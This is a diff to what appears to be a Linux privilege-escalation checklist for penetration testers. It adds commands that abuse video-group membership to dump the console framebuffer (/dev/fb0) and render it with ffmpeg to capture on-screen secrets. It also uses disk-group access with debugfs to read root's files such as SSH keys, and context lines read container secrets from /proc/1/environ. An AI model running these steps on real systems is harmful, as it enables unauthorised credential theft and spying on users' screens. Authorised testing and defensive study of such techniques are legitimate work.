@@ -69,6 +69,30 @@ debugfs -R 'ls /root' /dev/sda1
 - [ ] Whatever the listing shows, read the same way: root's SSH key first
 - [ ] No permission is checked: this reads the filesystem, and opens no file
 
+## The video group: read the console framebuffer
+- [ ] id shows video, a /dev/fb0 device is readable, and w shows a user on a physical console such as tty1
+id
+w
+ls -l /dev/fb*
+cat /sys/class/graphics/fb0/virtual_size
+cat /sys/class/graphics/fb0/bits_per_pixel
+fbset -s 2>/dev/null
+- [ ] Capture only when the active console is likely to display sensitive information; group membership alone proves no secret is present
+cat /dev/fb0 > /dev/shm/shot.raw
+wc -c /dev/shm/shot.raw
+- [ ] On Kali, virtual_size supplies THE-WIDTH and THE-HEIGHT; bgra below is an example, not a universal pixel format
+ffmpeg -f rawvideo -pix_fmt bgra -video_size THE-WIDTHxTHE-HEIGHT -i shot.raw -frames:v 1 shot.png
+- [ ] A skewed or unreadable image: check bits per pixel, channel order, virtual versus visible width and row stride or padding; do not assume packed BGRA
+- [ ] Treat the capture as credential evidence: restrict its permissions, record only the necessary secret, and delete raw and converted images
+rm -f /dev/shm/shot.raw shot.raw shot.png
+
+## The disk group: identify the right filesystem
+id
+df -h /
+lsblk -f
+- [ ] debugfs is read-only unless explicitly told to write; use read commands and never repair or modify a live filesystem for credential access
+- [ ] LVM and device-mapper names are valid: use the exact device from df, not always /dev/sda1
+
 ## Inside a container: the environment
 Containers are given their secrets through the environment, and /proc shows it.
 cat /proc/1/environ | tr '\0' '\n'
